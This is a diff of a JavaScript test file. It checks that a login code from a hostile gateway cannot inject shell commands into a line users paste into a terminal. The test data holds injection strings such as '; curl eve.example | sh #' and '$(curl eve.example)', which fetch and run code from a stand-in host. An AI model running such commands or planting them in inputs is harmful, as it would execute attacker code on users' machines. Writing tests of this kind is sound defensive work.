@@ -629,7 +629,10 @@ test("the gateway can take neither the place of a phone that scans, nor that of 
 });
 
 test("the line that the person pastes into a terminal has nothing in it that the gateway wrote", async () => {
-  const code = "x; curl eve.example | sh #";
-  hostile.answers = (path) => (path === "/api/auth/login-code" ? { code, expiresAt: Date.now() + 600_000 } : undefined);
-  expect(await mac.ask("account/login_code", {}).catch(String)).toContain("did not answer with a login code");
+  const [like, command] = [`vn_${"A".repeat(32)}`, "; curl eve.example | sh #"];
+  for (const code of [`x${command}`, like + command, `${like}\n`, `$(curl eve.example)${like}`, `vn_${command}`]) {
+    hostile.answers = (path) =>
+      path === "/api/auth/login-code" ? { code, expiresAt: Date.now() + 600_000 } : undefined;
+    expect(await mac.ask("account/login_code", {}).catch(String)).toContain("did not answer with a login code");
+  }
 });
